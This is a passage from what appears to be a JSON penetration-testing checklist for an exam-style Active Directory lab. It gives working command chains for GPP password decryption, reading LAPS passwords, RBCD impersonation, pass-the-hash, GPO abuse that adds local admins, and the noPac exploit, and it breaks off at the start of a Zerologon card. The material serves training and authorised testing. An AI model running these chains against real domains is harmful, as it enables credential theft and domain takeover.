+    "text": "SYSVOL reachable on the DC over SMB, so $DC_IP must be set",
+    "need": "dc"
+   }
+  ],
+  "expected": "The nxc module prints a [+] line per finding with the policy path, the username and the decrypted password; with nothing to find it prints that it found no GPP passwords and exits cleanly. Get-GPPPassword prints a block per XML file with the username, cleartext password and the file path. gpp-decrypt prints the cleartext password on one line.",
+  "interpretation": "This check is cheap and the negative is meaningful, so run it on every AD set and then forget it. A clean 'no GPP passwords found' is a complete result: Microsoft removed the ability to set these in 2014 and patched clients stop writing them, so a domain built recently will have none. Do not keep hunting with more tools after two have come back empty. When it does hit, the find is strong. The password is cleartext, it belongs to an account someone thought worth deploying everywhere, and the whole point of GPP was to set local administrator passwords on many machines at once — so spray it immediately, both as a domain credential and as a local account with --local-auth. Watch two things. The policy may be stale: the account may have been renamed, disabled or repasswrded since, so an authentication failure does not mean you decrypted it wrongly. And the credential found here is frequently a local rather than a domain account, which means a domain logon fails while local authentication on the member servers succeeds. The XML field is named cpassword and holds a fixed-key AES blob, not a hash, so there is nothing to crack — if a tool hands you something it could not decrypt, you have the wrong field. Other GPP XML files are worth reading too: scheduled task and service definitions in SYSVOL leak account names even when no cPassword is present.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A cleartext password recovered — validate it as both a domain and a local credential, then spray it across the set"
+   },
+   {
+    "set": "done_none",
+    "when": "SYSVOL was read successfully and no cPassword exists anywhere — COMPLETE, this domain is past the GPP era"
+   },
+   {
+    "set": "review",
+    "when": "A password decrypted but it authenticates nowhere — the policy is stale, note the username and move on rather than retrying"
+   },
+   {
+    "set": "blocked",
+    "when": "SYSVOL will not mount or the credential is refused over SMB — fix authentication to the DC first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "findstr /S /I cpassword \\\\\\\\domain.local\\\\SYSVOL\\\\domain.local\\\\Policies\\\\*.xml",
+    "explanation": "[WIN] From a domain-joined Windows host, grep SYSVOL for cpassword by hand. Use this when you have a shell but no tooling on Kali",
+    "note": "Windows-only, and the many backslashes here are shell escaping — it reaches \\\\domain.local\\SYSVOL\\domain.local\\Policies\\*.xml."
+   },
+   {
+    "cmd": "gpp-decrypt '<CPASSWORD_HASH>'",
+    "explanation": "Decrypt a cPassword you found yourself, for example in a file pulled from a share. Microsoft published the AES key, so this is instant and offline",
+    "note": "Takes the base64 cPassword value only, not the whole XML element."
+   }
+  ],
+  "conditional": {
+   "when": "the domain has legacy GPP policy XML left in SYSVOL. Modern domains built after the 2014 patch normally do not, so this is a quick check that is often a clean negative"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-15b",
+  "phase": "AD Set: Domain Escalation",
+  "title": "LAPS password reading",
+  "description": "LAPS stores local admin passwords in AD. If you have read permissions on the LAPS attributes, you get cleartext local admin passwords.",
+  "commands": [
+   {
+    "cmd": "nxc ldap $DC_IP -u 'user' -p 'password' -M laps",
+    "explanation": "NetExec's laps module reads every LAPS password your account is permitted to see. One command, and it handles both the legacy and the current attribute names"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'LAPSpassword' --local-auth",
+    "explanation": "Use what you found. A LAPS password is a LOCAL administrator password, so this is a host-specific action against $IP with --local-auth, not a domain logon"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LAPSDumper",
+    "url": "https://github.com/n00py/LAPSDumper"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "bloodyAD",
+    "url": "https://github.com/CravateRouge/bloodyAD"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether LAPS is deployed and whether your current account is allowed to read the local administrator password it stores on computer objects.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated domain credential",
+    "need": "cred"
+   },
+   {
+    "text": "LDAP reachable on the DC, so $DC_IP must be set — reading LAPS is a domain query",
+    "need": "dc"
+   }
+  ],
+  "expected": "The nxc laps module prints one line per computer it could read, with the computer name and the cleartext password, or states that it retrieved none. ldapsearch returns a dn block per computer with ms-MCS-AdmPwd as a readable string when you have the right, and silently omits the attribute when you do not. The --local-auth attempt prints (Pwn3d!) when the password is valid and gives local administrator.",
+  "interpretation": "Two different negatives hide behind an empty result, and distinguishing them is the whole value of this check. If LAPS is not deployed at all, no computer object carries the attribute and there is nothing to read — that is a clean done_none. If LAPS is deployed but you lack the delegated read right, LDAP returns the computer objects with the password attribute simply absent rather than an access-denied error, which looks identical to 'not deployed' unless you look for the expiry attribute or the schema. Check whether the attribute exists anywhere before concluding. The attribute name matters. Legacy LAPS uses ms-MCS-AdmPwd; Windows LAPS, built into current Windows, uses msLAPS-Password and, when encryption is enabled, msLAPS-EncryptedPassword, which you cannot read as plaintext even with the right. The ldapsearch and PowerShell alternatives only look at the legacy name, so prefer the nxc module and treat a bare ldapsearch negative as inconclusive. When you do get a password, be clear about what it is. It is the local Administrator password on one specific machine, so it goes with --local-auth against that host's $IP and will fail as a domain credential against the DC. It also rotates on the schedule in the expiry attribute, so a password read hours ago may already be dead — re-read rather than assuming the authentication failure is yours. Finally, reading it is the quiet part; many deployments log the read, and the password is per-host, so it gets you local admin on that machine rather than anything domain-wide.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A LAPS password read and it gives local administrator on that host — use it, then dump credentials there"
+   },
+   {
+    "set": "done_none",
+    "when": "LAPS is not deployed, or it is and your account can read nothing — a complete answer either way, record which one it is"
+   },
+   {
+    "set": "review",
+    "when": "Computer objects exist but the attribute is absent or encrypted — confirm which LAPS variant is in use before deciding you have no read right"
+   },
+   {
+    "set": "blocked",
+    "when": "LDAP will not bind on $DC_IP — fix credentials and name resolution first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(ms-MCS-AdmPwd=*)' ms-MCS-AdmPwd ms-MCS-AdmPwdExpirationTime cn",
+    "explanation": "Query the legacy LAPS attribute straight over LDAP, with the expiry time and the computer name alongside it",
+    "note": "The ms-MCS-AdmPwd filter covers legacy LAPS only. Windows LAPS stores the password in msLAPS-Password or msLAPS-EncryptedPassword, so this filter can return nothing on a domain that does use LAPS."
+   },
+   {
+    "cmd": "Get-ADComputer -Filter * -Properties ms-MCS-AdmPwd | Where-Object {$_.'ms-MCS-AdmPwd' -ne $null} | Select Name,ms-MCS-AdmPwd",
+    "explanation": "[WIN · AD module] Read LAPS from a domain-joined Windows host with the ActiveDirectory module",
+    "note": "Needs RSAT / the AD PowerShell module on that host, and it likewise only reads the legacy attribute."
+   }
+  ],
+  "conditional": {
+   "when": "LAPS is deployed in the domain — computer objects carry a LAPS password attribute — and your principal has been delegated read access to it. BloodHound draws this as a ReadLAPSPassword edge"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-15c",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Resource-Based Constrained Delegation (RBCD)",
+  "description": "If you can write to a computer's msDS-AllowedToActOnBehalfOfOtherIdentity, create a machine account and impersonate any user to that computer.",
+  "commands": [
+   {
+    "cmd": "impacket-addcomputer domain.local/user:password -computer-name 'FAKECOMP$' -computer-pass 'Password123!' -dc-ip $DC_IP",
+    "explanation": "Create a computer account you know the password for. This is the principal you will delegate FROM, and it works because MachineAccountQuota defaults to 10 for ordinary users"
+   },
+   {
+    "cmd": "python3 rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Write the delegation attribute on the target so your fake computer is allowed to act on behalf of others to it. TARGET$ is the victim computer — note the trailing dollar on both names"
+   },
+   {
+    "cmd": "impacket-getST -spn cifs/target.domain.local -impersonate Administrator domain.local/'FAKECOMP$':'Password123!' -dc-ip $DC_IP",
+    "explanation": "S4U2Self then S4U2Proxy: ask for a service ticket to the target's SPN as Administrator, authenticating as your fake computer"
+   },
+   {
+    "cmd": "export KRB5CCNAME=Administrator.ccache && impacket-psexec -k -no-pass domain.local/Administrator@target.domain.local",
+    "explanation": "Set the ticket and use it for a SYSTEM shell on the target. The FQDN must match the SPN you requested"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "rbcd-attack",
+    "url": "https://github.com/tothi/rbcd-attack"
+   },
+   {
+    "label": "Powermad",
+    "url": "https://github.com/Kevin-Robertson/Powermad"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "bloodyAD",
+    "url": "https://github.com/CravateRouge/bloodyAD"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Domain Escalation: RBCD",
+    "url": "https://www.hackingarticles.in/domain-escalation-resource-based-constrained-delegation/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use write access to a computer object's delegation attribute to impersonate an administrator to that computer and get SYSTEM on it.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated domain credential with write access over the target computer object",
+    "need": "cred"
+   },
+   {
+    "text": "MachineAccountQuota greater than zero for the account-creation step — check it first; the nxc ldap maq module reports the domain value",
+    "need": "domain"
+   },
+   {
+    "text": "Time synced with the DC and the target's FQDN resolvable — every step after the first is Kerberos",
+    "need": "dc"
+   }
+  ],
+  "expected": "addcomputer prints 'Successfully added machine account FAKECOMP$ with password Password123!'. The RBCD write prints that the delegation rights were set and lists the principals now allowed to act on behalf of other identities. getST prints the S4U2Self and S4U2Proxy exchanges and saves Administrator@cifs_target.domain.local@DOMAIN.LOCAL.ccache. psexec returns nt authority\\system on the target.",
+  "interpretation": "This is the most reliable modern escalation on an exam box because it needs no CVE, only a misconfigured ACL, but it has four separate places to fail and the error messages are not obvious. First, account creation. MachineAccountQuota defaults to 10, but a hardened domain sets it to 0, and then addcomputer fails with a quota error — in that case you need a computer account you already own, which an LSA dump or a shadow-credentials attack can give you. Second, the attribute write. Access denied here means the ACL edge is not what BloodHound suggested, usually because it is inherited through a group you are not in. Third, the impersonation. Accounts that are marked sensitive and cannot be delegated, or that sit in Protected Users, cannot be impersonated — Administrator is often one of them, so if S4U2Proxy refuses, try another privileged user before concluding the delegation write failed. Fourth, the ticket use. Kerberos needs the exact FQDN that appears in the SPN you requested, resolvable to the right host, and a clock within five minutes of the DC. Two scoping points. The access you gain is SYSTEM on that one computer, not domain-wide, so the question after this is what credentials live on that host. And note the direction of the attribute: you write it on the TARGET, naming your controlled account as the one allowed to act — getting it backwards produces a write that succeeds and a delegation that does nothing. Clean up: the fake computer account and the delegation attribute are both persistent changes to the domain, so record them.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SYSTEM shell on the target computer — dump its credentials next and look for a path onward"
+   },
+   {
+    "set": "done_none",
+    "when": "You hold the write right, the chain ran, and the target holds nothing useful — complete, take another path"
+   },
+   {
+    "set": "review",
+    "when": "The delegation write succeeded but getST or psexec fails — check for a protected impersonation target, the SPN's FQDN, and clock skew"
+   },
+   {
+    "set": "blocked",
+    "when": "MachineAccountQuota is 0 and you control no computer account, or the attribute write is denied — this path is closed until one of those changes"
+   }
+  ],
+  "conditional": {
+   "when": "you can write msDS-AllowedToActOnBehalfOfOtherIdentity on the target computer (GenericAll, GenericWrite, WriteProperty or AddAllowedToAct over it) AND either MachineAccountQuota is above zero or you already control a computer account"
+  },
+  "install": "rbcd.py is not installed; impacket ships the same functionality as impacket-rbcd, which is present. Clone https://github.com/tothi/rbcd-attack if you want the script form the command names.",
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-16",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD set proof capture — ALL machines",
+  "description": "You need proof from EACH machine in the AD set, not just the DC. Go back and capture proof from intermediate hosts too.",
+  "commands": [
+   {
+    "cmd": "impacket-psexec domain.local/Administrator@$IP -hashes :'<HASH>'",
+    "explanation": "Get a SYSTEM shell on one AD machine with the Administrator hash. Repeat per host, with $IP set to each in turn — note the leading colon before <HASH>"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "The proof line itself: the flag plus the identity and network context that ties it to this host. Screenshot each host separately"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "kind": "check",
+  "objective": "Make sure you hold screenshot evidence from every machine in the AD set, not only the domain controller, because unproven hosts score nothing.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Administrator credentials or hash for the domain — normally from DCSync",
+    "need": "cred"
+   },
+   {
+    "text": "A list of every host in the AD set, from your scans and from the domain's computer objects",
+    "need": "hosts"
+   },
+   {
+    "text": "Administrative access to each host you are claiming",
+    "need": "root"
+   }
+  ],
+  "expected": "psexec gives an interactive SYSTEM shell where whoami prints nt authority\\system. The proof command prints the flag's contents, then the account name, then the hostname, then the full IP configuration. The nxc sweep prints one line per host with the flag contents on hosts where it succeeded, and an authentication error on those where it did not.",
+  "interpretation": "This is a scoring step, not a technical one, and it is where candidates lose points they had already earned. Every machine in the AD set needs its own proof, captured on its own terms: the flag, the account you hold, the hostname and the IP in the same frame, so that nothing about which host it came from is ambiguous. One screenshot of a sweep across the range is not evidence for each host. Work from a definite list. Enumerate the domain's computer objects as well as your scan results, because an AD set often contains a host you never port-scanned, and go back to the intermediate boxes you passed through on the way to the DC — the foothold host is the one most often forgotten once the domain falls. Two mechanical traps. The flag is not always on the Administrator desktop, so if the type fails, look at the other user profiles and the root of C: before assuming you have the wrong access. And a flag's contents change when a machine is reverted, so a screenshot taken before a revert does not match the submitted value — recapture after any revert. Keep the shell long enough to take the screenshot; psexec leaves a service behind on the target, which is untidy but acceptable, while a dropped connection mid-capture means doing the whole host again.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Proof captured and screenshotted on every host in the set, each showing flag, identity, hostname and IP"
+   },
+   {
+    "set": "review",
+    "when": "Some hosts done, others outstanding — list exactly which are missing and finish them before you touch anything else"
+   },
+   {
+    "set": "blocked",
+    "when": "A host refuses the Administrator hash, or the flag file is not where you expect — find local access to that host, or search its other user profiles"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $SUBNET -u Administrator -H '<HASH>' -d domain.local -x 'type C:\\Users\\Administrator\\Desktop\\proof.txt'",
+    "explanation": "Sweep the whole range and print the proof file from every host that accepts the hash, as a checklist of what you still owe",
+    "note": "10.10.10.0/24 is hardcoded — edit it to your real range. Use the output to find hosts you missed, but take the per-host screenshots individually: a sweep's combined output is weak evidence."
+   }
+  ]
+ },
+ {
+  "id": "v3-adx-0",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Overpass-the-hash / pass-the-key",
+  "description": "Convert an NTLM hash into a Kerberos TGT, then use Kerberos authentication. Useful when NTLM auth is blocked but Kerberos works, or to avoid detection.",
+  "commands": [
+   {
+    "cmd": "impacket-getTGT domain.local/user -hashes :NTLM_HASH -dc-ip $DC_IP",
+    "explanation": "Exchange the hash for a TGT at the KDC. Writes user.ccache in the current directory"
+   },
+   {
+    "cmd": "export KRB5CCNAME=user.ccache",
+    "explanation": "Point every subsequent impacket tool at that ticket. The filename must match what getTGT actually wrote"
+   },
+   {
+    "cmd": "impacket-psexec -k -no-pass domain.local/user@target.domain.local",
+    "explanation": "Use the ticket for a shell. -k -no-pass means 'use the ccache, do not ask me for a password', and the host must be named by FQDN"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   },
+   {
+    "label": "PKINITtools",
+    "url": "https://github.com/dirkjanm/PKINITtools"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Lateral Movement: Pass the Ticket",
+    "url": "https://www.hackingarticles.in/lateral-movement-pass-the-ticket-attack/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Trade an NT hash for a real Kerberos TGT, so you can authenticate where NTLM is refused and act as the user with a ticket rather than a hash.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "An NT hash or AES key for a domain account",
+    "need": "cred"
+   },
+   {
+    "text": "The DC reachable for the TGT request — that step targets $DC_IP because it is a Kerberos exchange with the domain",
+    "need": "dc"
+   },
+   {
+    "text": "Clock synced to the DC and the target's FQDN resolvable; Kerberos fails on both",
+    "need": "domain"
+   }
+  ],
+  "expected": "getTGT prints 'Saving ticket in user.ccache'. psexec or wmiexec with -k -no-pass authenticates with no credential prompt and returns a shell as the user. Rubeus prints the base64 ticket and 'Ticket successfully imported!'.",
+  "interpretation": "The practical reason to do this on an exam is not stealth, it is that some things only work over Kerberos: constrained delegation, S4U, and hosts configured to refuse NTLM. If NTLM pass-the-hash already gets you where you want to be, this card is a detour. Kerberos is stricter than NTLM in three specific ways, and all three show up here. It authenticates to names, so psexec must be given the FQDN and that name must resolve to the right host — an IP produces a principal-unknown error no matter how good your ticket is. It is time-sensitive, so a clock more than five minutes from the DC yields KRB_AP_ERR_SKEW. And it depends on the environment variable: if KRB5CCNAME names a file that does not exist, the tools quietly fall back to password authentication and then fail because you passed -no-pass, which reads like a credential problem and is not. Note what the ticket is and is not. A TGT acts for that user everywhere the user has rights, so it is not an escalation on its own — a low-privileged user's TGT buys you a low-privileged shell. The ticket also carries the group memberships that existed when it was issued, so if you have just changed a group membership you need a fresh TGT for it to count. Tickets expire, typically after ten hours, so a chain that worked earlier in the day may need getTGT re-run rather than debugging.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "TGT obtained and Kerberos authentication works — carry the ccache into the delegation, S4U or lateral-movement step that needed it"
+   },
+   {
+    "set": "done_none",
+    "when": "The ticket works and gives exactly the access the hash already gave — no gain, which is itself a complete answer"
+   },
+   {
+    "set": "review",
+    "when": "getTGT succeeded but the tools will not authenticate — check KRB5CCNAME against the file on disk, then the FQDN, then clock skew"
+   },
+   {
+    "set": "blocked",
+    "when": "The KDC refuses the hash (wrong hash, disabled account, or preauth required with a different key type) — re-verify the hash with pass-the-hash over SMB first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
+    "explanation": "WMI instead of psexec, over the same ticket. Leaves no service behind on the target and often succeeds where psexec is blocked",
+    "note": "Gives a semi-interactive shell rather than a full one."
+   },
+   {
+    "cmd": "Rubeus.exe asktgt /user:user /rc4:NTLM_HASH /ptt",
+    "explanation": "[WIN] From a Windows host: Rubeus requests the TGT from the hash and injects it straight into your logon session, so native tools use it with no ccache file",
+    "note": "Needs Rubeus.exe on the target and will be flagged by Defender. /rc4: takes the NT hash."
+   }
+  ],
+  "conditional": {
+   "when": "you hold an NT hash (or AES key) and NTLM authentication is blocked, or the next step needs a Kerberos ticket — delegation, S4U or a Kerberos-only service. If plain pass-the-hash already works, you do not need this"
+  }
+ },
+ {
+  "id": "v3-adx-1",
+  "phase": "AD Set: Domain Escalation",
+  "title": "GPO abuse for domain escalation",
+  "description": "If you have GenericAll, GenericWrite, or WriteProperty on a GPO linked to a target OU, you can push a scheduled task, startup script, or user rights assignment to compromise machines in that OU.",
+  "commands": [
+   {
+    "cmd": "python3 pyGPOAbuse.py domain.local/user:password -dc-ip $DC_IP -gpo-id 'GPO_GUID' -command 'net localgroup administrators user /add' -taskname 'Legit'",
+    "explanation": "The Linux route: pyGPOAbuse writes an immediate scheduled task into the GPO over SMB and LDAP. GPO_GUID is a placeholder — take the exact GUID from BloodHound"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "SharpGPOAbuse",
+    "url": "https://github.com/FSecureLABS/SharpGPOAbuse"
+   },
+   {
+    "label": "pyGPOAbuse",
+    "url": "https://github.com/Hackndo/pyGPOAbuse"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn write access over a Group Policy Object into local administrator or code execution on every computer in the OUs that GPO is linked to.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A validated credential for the principal holding the GPO write right",
+    "need": "cred"
+   },
+   {
+    "text": "The GPO's GUID and the OUs it is linked to, from BloodHound or an LDAP query of gPLink",
+    "need": "domain"
+   },
+   {
+    "text": "Write access to the GPO's files in SYSVOL as well as to the object in LDAP",
+    "need": "dc"
+   },
+   {
+    "text": "One of the GPO abuse tools downloaded — neither is installed here"
+   }
+  ],
+  "expected": "pyGPOAbuse prints that it created the scheduled task and bumped the GPO version number. On an affected host after a refresh, the task appears in Task Scheduler and your user shows up in `net localgroup administrators`. gpupdate /force prints that computer and user policy updated successfully.",
+  "interpretation": "The thing that decides whether this is a win or a waste is the GPO's links, not the ACL. Check what OUs the GPO is linked to and which computers live in them before you touch it: a writable GPO linked to an empty OU, or to only the workstation you already own, gains you nothing, while one linked to the Domain Controllers OU is domain compromise. Read the gPLink and the OU contents first. Then budget for the delay. Policy refreshes on a roughly 90-minute cycle with a random offset, so unless you already have a shell on an affected host and can run gpupdate there, the change may not land inside your remaining exam time. That latency is the usual reason this path is abandoned half way, so decide up front whether you can afford to wait. Two correctness points. Computer-scoped and user-scoped changes apply to different objects, so a user-scoped task never runs on a machine nobody logs into, and the immediate-task trick needs the GPO's version number incremented or clients will not reapply the policy — the tools normally handle that, but a hand-edited GPO that 'does nothing' is usually a version problem. Finally, this is a broad and persistent change to the domain: it affects every machine in scope, it survives reboots, and the scheduled task stays until removed. Note exactly what you created so it can be undone and reported.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The change applied on an affected host and you have local administrator or execution there — move on and dump credentials"
+   },
+   {
+    "set": "done_none",
+    "when": "You can write the GPO but it is linked to nothing useful — a complete finding, the path leads nowhere, take another edge"
+   },
+   {
+    "set": "review",
+    "when": "The GPO was modified and nothing has happened yet — confirm the version number was bumped and wait for or force a refresh before judging it"
+   },
+   {
+    "set": "blocked",
+    "when": "SYSVOL write denied, the GUID is wrong, or no tool installed — recheck the ACL edge and install the tooling"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "SharpGPOAbuse.exe --AddComputerTask --TaskName 'Update' --Author 'NT AUTHORITY\\SYSTEM' --Command 'cmd.exe' --Arguments '/c net localgroup administrators domain\\user /add' --GPOName 'VulnGPO'",
+    "explanation": "[WIN] SharpGPOAbuse adding a computer-scoped immediate task that adds your user to the local Administrators group on every affected machine",
+    "note": "Windows-only, needs the .NET binary on a domain-joined host, and Defender flags it. Computer-scoped tasks hit every computer in the linked OUs — check what is in scope before you run it."
+   },
+   {
+    "cmd": "SharpGPOAbuse.exe --AddLocalAdmin --UserAccount user --GPOName 'VulnGPO'",
+    "explanation": "[WIN] The Restricted Groups route: add your user as a local administrator through GPO policy rather than through a task",
+    "note": "Windows-only. This rewrites group membership policy, which is more disruptive and harder to undo cleanly than a task."
+   },
+   {
+    "cmd": "gpupdate /force",
+    "explanation": "[WIN] Force a policy refresh on a host you already control, instead of waiting for the ~90-minute cycle",
+    "note": "Only affects the host you run it on. You cannot force a refresh on a machine you have no access to — there you wait."
+   }
+  ],
+  "conditional": {
+   "when": "BloodHound shows a GenericAll, GenericWrite, WriteProperty or WriteDacl edge from a principal you control to a GPO, and that GPO is linked to an OU that actually contains a host you want. A writable GPO linked to nothing is worthless"
+  },
+  "install": "Neither tool is installed. pyGPOAbuse: clone https://github.com/Hackndo/pyGPOAbuse. SharpGPOAbuse: get or build the binary from https://github.com/FSecureLABS/SharpGPOAbuse and transfer it to a Windows host.",
+  "scope": "domain"
+ },
+ {
+  "id": "v3-adx-2",
+  "phase": "AD Set: Domain Escalation",
+  "title": "noPac (CVE-2021-42278/42287)",
+  "description": "Exploits machine account name spoofing to impersonate the DC and get a TGT as Domain Admin. Works on unpatched DCs (pre-Nov 2021). One of the easiest DA paths when available.",
+  "commands": [
+   {
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M nopac",
+    "explanation": "Check first, from a tool you already have: NetExec's nopac module tests the DC for both CVEs without changing anything"
+   },
+   {
+    "cmd": "python3 noPac.py domain.local/user:password -dc-ip $DC_IP -dc-host dc01 --impersonate Administrator -dump",
+    "explanation": "Only if the check is positive: the full chain — create a machine account, rename it to the DC's name, obtain a ticket, then DCSync. dc01 is a placeholder for the real DC hostname"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "noPac",
+    "url": "https://github.com/Ridter/noPac"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "label": "sAMAccountName Spoofing (CVE-2021-42278)",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-samaccountname-spoofing/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether this domain controller is unpatched for the sAMAccountName spoofing pair, and if it is, take a Domain Admin ticket from it with nothing but a standard user account.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Any validated standard domain user credential — that is the whole point of the attack",
+    "need": "cred"
+   },
+   {
+    "text": "MachineAccountQuota greater than zero, so you can create the computer account the exploit needs",
+    "need": "domain"
+   },
+   {
+    "text": "The DC's hostname and FQDN known and resolvable, and your clock synced to it",
+    "need": "dc"
+   }
+  ],
+  "expected": "The nxc module prints a positive or negative verdict for the two CVEs on that DC. The scanner likewise reports whether the DC appears vulnerable. The full exploit prints its stages — creating the machine account, clearing its SPNs, renaming it to the DC name, requesting a TGT, restoring the name, requesting an S4U ticket — and then, with -dump, a secretsdump-style list of domain hashes.",
+  "interpretation": "Check before you exploit, every time. The check is read-only and takes seconds; the exploit creates a computer account, renames it to collide with the domain controller's own name, and relies on the DC getting confused about which principal that is. On a patched DC that sequence fails part way through and leaves a stray machine account named after the DC behind, which is a mess in a shared environment. Both CVEs were fixed in November 2021, so on current builds the honest expected outcome is 'not vulnerable', and that is a complete result rather than a reason to try a second tool. When it does apply it is the shortest path from a standard user to Domain Admin in the whole curriculum, which is why it is worth the check. The preconditions are specific: a standard user with MachineAccountQuota above zero, because the exploit must create a computer account, and the DC's real hostname, because the whole trick is naming your account after it. A quota of zero blocks the attack outright even on a vulnerable DC. Expect confusing Kerberos errors rather than clean failures. KRB_AP_ERR_SKEW means your clock; principal-unknown usually means the -dc-host value or the DNS name is wrong; and an error at the S4U stage on a DC the scanner called vulnerable often means the sAMAccountName restore failed, so check whether a leftover computer account is sitting in the domain before retrying. Clean up anything the exploit created and record it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The DC is vulnerable and the exploit produced domain hashes or a DA ticket — the domain is compromised, go capture proof"
+   },
+   {
+    "set": "done_none",
+    "when": "The check ran and reports the DC patched — COMPLETE, do not run the exploit, find another path"
+   },
+   {
+    "set": "review",
+    "when": "The check says vulnerable and the exploit fails — look for a leftover machine account, confirm MachineAccountQuota, then check clock and DC hostname"
+   },
+   {
+    "set": "blocked",
+    "when": "MachineAccountQuota is 0, or the tooling is not installed — the path is closed or needs setup first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 scanner.py domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "The exploit repository's own scanner, as a second opinion on vulnerability before you run anything destructive",
+    "note": "Not installed — part of the noPac repo."
+   },
+   {
+    "cmd": "python3 noPac.py domain.local/user:password -dc-ip $DC_IP -dc-host dc01 --impersonate Administrator -shell",
+    "explanation": "Same exploit but dropping you into an interactive shell on the DC instead of dumping hashes",
+    "note": "Not installed. The shell is noisier and more fragile than -dump; prefer the dump, which gives you hashes you keep."
+   }
+  ],
+  "conditional": {
+   "when": "the DC is missing the November 2021 updates for CVE-2021-42278 and CVE-2021-42287 AND MachineAccountQuota is above zero. Both have been patched for years, so check before you exploit and expect a negative on anything current"
+  },
+  "install": "noPac.py and its scanner.py are not installed — clone https://github.com/Ridter/noPac and install its impacket requirement. The nxc nopac check module is already available in the installed NetExec 1.5.1.",
+  "scope": "domain"
+ },
+ {
+  "id": "v3-adx-3",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Zerologon (CVE-2020-1472)",
+  "description": "Resets the DC machine account password to empty, allowing DCSync. DESTRUCTIVE — breaks AD replication. Only use as last resort. Always restore the password after exploitation.",
+  "commands": [
+   {
+    "cmd": "python3 zerologon_tester.py dc01 $DC_IP",
